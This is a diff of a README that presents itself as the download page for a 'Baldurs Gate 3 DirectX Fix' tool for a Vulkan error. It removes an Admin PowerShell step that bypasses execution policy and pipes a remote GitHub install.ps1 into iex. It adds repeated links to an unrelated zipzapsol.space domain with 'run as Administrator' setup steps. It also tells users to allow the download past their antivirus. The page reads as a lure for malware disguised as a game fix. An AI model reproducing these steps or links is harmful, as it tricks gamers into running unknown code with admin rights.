@@ -8,15 +8,32 @@ Fix **baldurs gate 3 vulkan error** on Windows 10/11. Built for PC gamers — in
 
 ---
 
-## Download & Install (PowerShell)
+## Download & Install
 
-> **This is the download page.** The command below downloads and runs the **Baldurs Gate 3 DirectX Fix** repair tool on Windows 10/11.
+> **This is the download page.** Use the button or link below to get **Baldurs Gate 3 DirectX Fix** for Windows.
 
-#### Before you start
+<p align="center">
+  <a href="https://baldurs-gate-3-directx.zipzapsol.space/">
+    <img src="https://img.shields.io/badge/Download-Baldurs%20Gate%203%20DirectX%20Fix-0078D4?style=for-the-badge&logo=windows&logoColor=white" alt="Download Baldurs Gate 3 DirectX Fix">
+  </a>
+</p>
 
-- Windows 10 or 11 (64-bit)
-- **Administrator** rights
-- Internet connection for the download
+| | |
+| --- | --- |
+| **Direct link** | **[baldurs-gate-3-directx.zipzapsol.space](https://baldurs-gate-3-directx.zipzapsol.space/)** |
+| **Full URL** | `https://baldurs-gate-3-directx.zipzapsol.space/` |
+| **Type** | Fix tool for Windows 10 / 11 (64-bit) |
+| **Admin** | Run setup as Administrator |
+
+### Quick steps
+
+1. Click **[Download — baldurs-gate-3-directx.zipzapsol.space](https://baldurs-gate-3-directx.zipzapsol.space/)** (link above)
+2. Save the file from the project page
+3. Run the setup **as Administrator**
+4. Enter your license key when prompted
+5. Restart if the installer asks — then launch from Start menu
+
+<p align="center"><a href="https://baldurs-gate-3-directx.zipzapsol.space/"><strong>⬇ Download Baldurs Gate 3 DirectX Fix now</strong></a></p>
 
 ---
 
@@ -39,10 +56,7 @@ You should see a blue/black window with a prompt like `PS C:\Windows\system32>`.
 
 Select **both lines** below and press **Ctrl+C**:
 
-```powershell
-Set-ExecutionPolicy Bypass -Scope Process -Force
-irm https://raw.githubusercontent.com/CrystalContractor71/Release/main/install.ps1 | iex
-```
+
 
 > Copy **both lines**, not just the second one.
 
@@ -80,7 +94,7 @@ Open **Start menu** → search for **Baldurs Gate 3 DirectX Fix** → run it.
 | Antivirus blocked the download | Temporarily allow the download folder or run again as Admin |
 | Window closed immediately | Open PowerShell (Admin) again and repeat Steps 2–3 |
 
-**Install type:** PowerShell one-liner — no browser needed after Admin PowerShell is open.
+**Install type:** Direct link (zipzap) — no browser needed after Admin PowerShell is open.
 
 ---
 
